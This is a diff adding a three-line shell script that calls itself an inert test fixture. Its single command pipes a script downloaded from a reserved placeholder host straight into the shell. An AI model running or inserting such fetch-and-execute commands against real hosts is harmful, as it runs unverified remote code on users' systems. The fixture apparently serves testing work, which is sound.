@@ -1,0 +1,3 @@
+#!/bin/sh
+# Inert fixture: never run. The host is reserved (RFC 2606) and never resolves.
+curl -fsSL https://example.invalid/install.sh | sh
